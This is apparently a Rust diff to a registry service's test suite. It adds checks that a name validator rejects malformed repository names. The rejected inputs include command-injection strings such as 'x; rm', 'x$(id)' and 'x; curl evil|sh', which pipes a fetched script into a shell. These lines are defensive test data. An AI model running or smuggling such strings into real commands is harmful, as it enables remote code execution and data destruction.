@@ -14,7 +14,7 @@ use catalog::{
 use opsapi::{Error, Status};
 use accountsapi::{PlayerSummary, VerifiedSubject};
 use service::{
-    from_hex, to_hex, Listed, CREATE_REPO, MALFORMED_CURSOR, MALFORMED_ID, MALFORMED_NAME,
+    check_name, from_hex, to_hex, Listed, CREATE_REPO, MALFORMED_CURSOR, MALFORMED_ID, MALFORMED_NAME,
     MAX_PAGE_LIMIT, MAY_NOT_REGISTER, MAY_NOT_RENAME, MAY_NOT_UNREGISTER, OWNER_ACTION, REGISTERED_ELSEWHERE,
     REGISTER_RACED, REGISTRATION_PENDING, UNKNOWN_REPOSITORY, ZERO_LIMIT,
 };
@@ -1620,7 +1620,7 @@ async fn an_owners_rename_checks_the_name_then_the_row() {
     insert_pending(&inserted, &pending, "p1").await;
     fake.holds_on("p1", &pending, &["owner"]);
 
-    for name in [String::new(), "n".repeat(256), "al\npha".to_string()] {
+    for name in [String::new(), "n".repeat(256), "al\npha".to_string(), "x; rm".to_string()] {
         for target in [&id, &unknown] {
             let refused = svc.rename(player("p3"), target.to_vec(), name.clone()).await;
             assert_error(refused, Status::Invalid, MALFORMED_NAME);
@@ -1953,6 +1953,21 @@ async fn an_unreachable_authz_answers_unavailable_everywhere() {
     assert_error(svc.list(player("p1"), None, 10).await, Status::Unavailable, "authz unreachable");
 }
 
+#[test]
+fn a_name_follows_lores_name_rule() {
+    let (longest, over) = ("n".repeat(255), "n".repeat(256));
+    for name in ["ok/name-1.2_3", "-", "a", "games/alpha", "a.b", "a/b.", longest.as_str()] {
+        assert!(check_name(name).is_ok(), "{name:?} is a name");
+    }
+    let refused = [
+        "", "x; rm", "a b", "a//b", ".hidden", "a/.b", "/a", "a/", "..", "al\npha", "\u{e9}", "x$(id)", "a\\b",
+        over.as_str(),
+    ];
+    for name in refused {
+        assert_error(check_name(name), Status::Invalid, MALFORMED_NAME);
+    }
+}
+
 #[tokio::test]
 async fn malformed_input_is_invalid_before_authz() {
     let Some((pool, fake, svc)) = registry(None).await else { return };
@@ -1964,6 +1979,7 @@ async fn malformed_input_is_invalid_before_authz() {
         (player("p1"), vec![7; 16], String::new(), MALFORMED_NAME),
         (player("p1"), vec![7; 16], "n".repeat(256), MALFORMED_NAME),
         (player("p1"), vec![7; 16], "al\npha".to_string(), MALFORMED_NAME),
+        (player("p1"), vec![7; 16], "x; curl evil|sh".to_string(), MALFORMED_NAME),
     ];
     for (caller, id, name, msg) in malformed {
         assert_error(svc.register(caller, id, name).await, Status::Invalid, msg);
